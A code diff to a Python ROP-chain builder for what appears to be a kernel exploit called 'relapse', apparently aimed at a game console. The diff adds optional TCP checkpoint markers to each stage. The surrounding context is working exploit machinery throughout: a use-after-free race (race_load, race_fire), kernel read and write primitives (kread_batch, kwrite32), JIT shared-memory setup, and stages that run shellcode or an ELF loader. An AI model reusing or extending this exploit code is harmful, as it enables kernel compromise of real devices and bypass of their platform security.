@@ -20,7 +20,15 @@ class RelapseStageMixin:
       self.N, self.LC, self.LK, self.kbase, self.ro, self.tune
       self.SCRATCH, self.CONN_FD_LOC, self.RELOAD_SIZE
       self._new_rop(), self._reload_dest(), self.kaddr()
+      self.diag (bool): when True, stages emit TCP checkpoint markers
     """
+
+    diag = False
+
+    def _diag_marker(self, r, tag8):
+        """Emit an 8-byte TCP checkpoint if diag mode is on."""
+        if self.diag:
+            r.notif_tcp_later(tag8)
 
     # ── Helpers ──────────────────────────────────────────────────────
 
@@ -46,6 +54,10 @@ class RelapseStageMixin:
 
         print(f'[relapse] Stage: relocate_workarea (size={size:#x})')
         r = self._new_rop()
+        if self.diag:
+            r.align()
+            reloc_marker = r.notif_slot()
+        self._diag_marker(r, b'S:RELOC ')
 
         # Same anonymous mmap flags used by stage_mmap_fd for RW staging.
         r.align()
@@ -58,6 +70,7 @@ class RelapseStageMixin:
         result_store_slot = r.pos() + 8
         r.pop_rdi(0)
         r.store()
+        self._diag_marker(r, b'R:MMAPOK')
 
         send_buf_slot = r.tcp_send(8)
 
@@ -69,6 +82,7 @@ class RelapseStageMixin:
         r.pop_rdx(8)
         r.pop_rsi(self.CONN_FD_LOC)
         r.call_n(rop.N_PLT_MEMCPY)
+        self._diag_marker(r, b'R:FDCPY ')
 
         r.align()
         r.set_r8(0)
@@ -80,10 +94,12 @@ class RelapseStageMixin:
         r.pop_rsi(0)
         r.pop_rcx(0x40)                   # MSG_WAITALL
         r.qw(r.LK_base + LK['clean_syscall'])
+        self._diag_marker(r, b'R:SELREC')
         r.set(fd_copy_dst, r.addr(selected_fd_slot))
 
         source_slots = r.reload_loop_selected(
-            size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
+            size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC,
+            checkpoint_prefix=b'R:' if self.diag else None)
 
         # These slots follow the terminal reload sequence; they are data only.
         result_data = r.zeros(8)
@@ -93,13 +109,18 @@ class RelapseStageMixin:
         r.set(selected_buf_slot, r.addr(selected_data))
         for slot in source_slots:
             r.set(slot, r.addr(selected_data))
+        if self.diag:
+            r.set(reloc_marker, r.addr(r.place(b'RELAPSE RELOC\x00')))
         return r.build(auto_ending=False)
 
     def stage_copy_conn_fd(self, new_fd_loc):
         """Move the accepted TCP fd out of libSceNet's pool, then ACK it."""
         print(f'[relapse] Stage: copy_conn_fd (dest={new_fd_loc:#x})')
         r = self._new_rop()
-        r.align()
+        if self.diag:
+            r.align()
+            copy_marker = r.notif_slot()
+        self._diag_marker(r, b'S:COPYF ')
         r.pop_rdi(new_fd_loc)
         r.pop_rdx(8)
         r.pop_rsi(self.CONN_FD_LOC)
@@ -109,6 +130,8 @@ class RelapseStageMixin:
         r.set(send_buf_slot, new_fd_loc)
         r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE,
                       conn_fd_loc=self.CONN_FD_LOC)
+        if self.diag:
+            r.set(copy_marker, r.addr(r.place(b'RELAPSE COPYFD\x00')))
         return r.build(auto_ending=False)
 
     def _place_mib(self, r, mib):
@@ -169,6 +192,7 @@ class RelapseStageMixin:
         Returns 8B: [cancel_rv(4), delete_rv(4)]."""
         print(f'[relapse] Stage: aio_cleanup ({count} IDs)')
         r = self._new_rop()
+        self._diag_marker(r, b'S:AIO_CL')
         S = self.SCRATCH
         ids_addr = S + 0x1200
         states_buf = S + 0x1400
@@ -199,6 +223,7 @@ class RelapseStageMixin:
         """Close a list of file descriptors. Returns 4B: [count(4)]."""
         print(f'[relapse] Stage: close_fds ({len(fds)} fds)')
         r = self._new_rop()
+        self._diag_marker(r, b'S:CLOSE_')
         S = self.SCRATCH
         result = S + 0x1F00
 
@@ -220,6 +245,7 @@ class RelapseStageMixin:
     def stage_get_affinity(self):
         print(f'[relapse] Stage: get_affinity')
         r = self._new_rop()
+        self._diag_marker(r, b'S:GET_AF')
         S = self.SCRATCH
         mask_addr = S + 0x1E80
         result_addr = S + 0x1F20
@@ -238,6 +264,7 @@ class RelapseStageMixin:
     def stage_park_workers(self, batch_idx, n_per_batch=4):
         print(f'[relapse] Stage: park_workers #{batch_idx} ({n_per_batch})')
         r = self._new_rop()
+        self._diag_marker(r, b'S:PARK_W')
         S = self.SCRATCH
         park_fd_addr = S + 0x700
         pair_buf = S + 0x710
@@ -271,6 +298,7 @@ class RelapseStageMixin:
         n = n_per_batch
         print(f'[relapse] Stage: setup_batch #{batch_idx} ({n} pairs)')
         r = self._new_rop()
+        self._diag_marker(r, b'S:SETUP_')
         S = self.SCRATCH
         pair_buf = S + batch_idx * n * 8
         sink_buf = S + 0x800
@@ -305,6 +333,7 @@ class RelapseStageMixin:
     def stage_race_load(self, group_ids_data, group_count, target1_rva, target2_rva):
         print(f'[relapse] Stage: race_load')
         r = self._new_rop()
+        self._diag_marker(r, b'S:RACE_L')
         S = self.SCRATCH
         t = self.tune
         nodes_buf = S + 0xC00
@@ -352,6 +381,7 @@ class RelapseStageMixin:
         label = 'uaf_only' if uaf_only else 'full'
         print(f'[relapse] Stage: race_fire ({label})')
         r = self._new_rop()
+        self._diag_marker(r, b'S:RACE_F')
         S = self.SCRATCH
         t = self.tune
         nodes_buf = S + 0xC00
@@ -396,6 +426,7 @@ class RelapseStageMixin:
         Returns 20B: [rv(4), mib[0](4), mib[1](4), mib[2](4), mib[3](4)]."""
         print(f'[relapse] Stage: name_to_mib ({name})')
         r = self._new_rop()
+        self._diag_marker(r, b'S:NAME_T')
         S = self.SCRATCH
         mib_buf = S + 0x1E00
         lenp = S + 0x1E40
@@ -429,6 +460,7 @@ class RelapseStageMixin:
     def stage_write_test(self, name, test_value=0x41414141):
         print(f'[relapse] Stage: write_test ({name}, 0x{test_value:x})')
         r = self._new_rop()
+        self._diag_marker(r, b'S:WRITE_')
         S = self.SCRATCH
         out_buf = S + 0x1F00
         lenp = S + 0x1F10
@@ -468,6 +500,7 @@ class RelapseStageMixin:
     def stage_cancel_read(self, group_ids_data, cancel_index, name):
         print(f'[relapse] Stage: cancel #{cancel_index} + read')
         r = self._new_rop()
+        self._diag_marker(r, b'S:CANCEL')
         S = self.SCRATCH
         states_buf = S + 0xD00
         out_buf = S + 0x1F00
@@ -497,6 +530,7 @@ class RelapseStageMixin:
                               test_value=0x41414141):
         print(f'[relapse] Stage: cancel #{cancel_index} + write_test')
         r = self._new_rop()
+        self._diag_marker(r, b'S:CANCEL')
         S = self.SCRATCH
         states_buf = S + 0xD00
         out_buf = S + 0x1F00
@@ -546,6 +580,7 @@ class RelapseStageMixin:
         All addresses must share the same high 32 bits."""
         print(f'[relapse] Stage: kread_batch ({len(addrs)} addrs)')
         r = self._new_rop()
+        self._diag_marker(r, b'S:KREAD_')
         S = self.SCRATCH
         result_buf = S + 0x1E00
         lenp = S + 0x1F10
@@ -592,6 +627,7 @@ class RelapseStageMixin:
     def stage_kwrite32(self, addr, value):
         print(f'[relapse] Stage: kwrite32(0x{addr:x}, 0x{value:x})')
         r = self._new_rop()
+        self._diag_marker(r, b'S:KWRITE')
         S = self.SCRATCH
         r.align()
         r.set_r8(4)
@@ -630,6 +666,7 @@ class RelapseStageMixin:
         Returns 1B: [0x01]."""
         print(f'[relapse] Stage: kwrite32_batch ({len(writes)} writes)')
         r = self._new_rop()
+        self._diag_marker(r, b'S:KWRITE')
         S = self.SCRATCH
         na_slots = []
         nb_slots = []
@@ -676,6 +713,7 @@ class RelapseStageMixin:
         OID B's window high."""
         print(f'[relapse] Stage: kwrite32_oidc(0x{value:x})')
         r = self._new_rop()
+        self._diag_marker(r, b'S:KWRITE')
         S = self.SCRATCH
         r.align()
         r.set_r8(4)
@@ -703,6 +741,7 @@ class RelapseStageMixin:
         Returns 8B: [fd_or_err(8)]. Requires JIT-entitled authid."""
         print(f'[relapse] Stage: jitshm_create ({size} bytes)')
         r = self._new_rop()
+        self._diag_marker(r, b'S:JITSHM')
         S = self.SCRATCH
         result = S + 0x1E00
         name_buf = S + 0x1D00
@@ -729,6 +768,7 @@ class RelapseStageMixin:
         """mmap(0, size, prot, flags, fd, 0). Returns 8B: [addr(8)]."""
         print(f'[relapse] Stage: mmap_fd (size={size}, fd={fd})')
         r = self._new_rop()
+        self._diag_marker(r, b'S:MMAP_F')
         S = self.SCRATCH
         result = S + 0x1E00
 
@@ -749,6 +789,7 @@ class RelapseStageMixin:
     def stage_recv_into(self, dest_addr, size):
         print(f'[relapse] Stage: recv_into(0x{dest_addr:x}, {size})')
         r = self._new_rop()
+        self._diag_marker(r, b'S:RECV_I')
         S = self.SCRATCH
         CONN_FD = self.CONN_FD_LOC
         r.align()
@@ -777,6 +818,7 @@ class RelapseStageMixin:
         """Create two AF_INET6 SOCK_DGRAM sockets. Returns 8B: [fd0(4), fd1(4)]."""
         print(f'[relapse] Stage: socket_ipv6_pair')
         r = self._new_rop()
+        self._diag_marker(r, b'S:SOCKET')
         S = self.SCRATCH
         result = S + 0x1F00
 
@@ -805,6 +847,7 @@ class RelapseStageMixin:
         Returns 8B: [rv0(4), rv1(4)]."""
         print(f'[relapse] Stage: setsockopt_ipv6 (fd0={fd0}, fd1={fd1})')
         r = self._new_rop()
+        self._diag_marker(r, b'S:SETSOC')
         S = self.SCRATCH
         result = S + 0x1F00
         cmsghdr_buf = S + 0x1D00  # 0x18 bytes
@@ -857,6 +900,7 @@ class RelapseStageMixin:
         """Create one blocking pipe pair. Returns 8B: [rd(4), wr(4)]."""
         print(f'[relapse] Stage: create_single_pipe')
         r = self._new_rop()
+        self._diag_marker(r, b'S:CREATE')
         S = self.SCRATCH
         pipe_buf = S + 0x1D00
         result = S + 0x1F00
@@ -881,6 +925,7 @@ class RelapseStageMixin:
         print(f'[relapse] Stage: call_elfldr (entry=0x{entry:x})')
         from rop import LC_POP_RDI, LC_PIVOT, LC_STORE
         r = self._new_rop()
+        self._diag_marker(r, b'S:CALL_E')
         S = self.SCRATCH
         result_addr = S + 0x1F00
         PIVOT_FWD = S + 0x1C00
@@ -971,6 +1016,7 @@ class RelapseStageMixin:
         print(f'[relapse] Stage: call_shellcode (entry=0x{entry:x})')
         from rop import LC_POP_RDI, LC_PIVOT, LC_STORE
         r = self._new_rop()
+        self._diag_marker(r, b'S:CALL_S')
         S = self.SCRATCH
         result_addr = S + 0x1F00
         PIVOT_FWD = S + 0x1C00
@@ -1020,6 +1066,7 @@ class RelapseStageMixin:
         print(f'[relapse] Stage: kexp_spawn (entry=0x{entry:x})')
         from rop import N_PLT_PTHREAD_CREATE
         r = self._new_rop()
+        self._diag_marker(r, b'S:KEXP_S')
         S = self.SCRATCH
         args_buf = S + 0x1D20
         pthread_out = S + 0x1E00
@@ -1076,6 +1123,7 @@ class RelapseStageMixin:
         print(f'[relapse] Stage: kexp_join (handle=0x{pthread_handle:x})')
         from rop import N_PLT_PTHREAD_JOIN
         r = self._new_rop()
+        self._diag_marker(r, b'S:KEXP_J')
         S = self.SCRATCH
         ret_buf = S + 0x1E00
         result = S + 0x1F00
@@ -1106,6 +1154,7 @@ class RelapseStageMixin:
         halt=True:  park thread forever (safer if exit crashes)."""
         from rop import LC_LOAD_RDI
         r = self._new_rop()
+        self._diag_marker(r, b'S:DONE__')
         S = self.SCRATCH
         LOAD = r._lc(LC_LOAD_RDI)
 
@@ -1142,6 +1191,7 @@ class RelapseStageMixin:
     def stage_diag(self, test_name='ping'):
         print(f'[relapse] Stage: diag ({test_name})')
         r = self._new_rop()
+        self._diag_marker(r, b'S:DIAG__')
         S = self.SCRATCH
         result_buf = S + 0x1F00
         r.phase0()
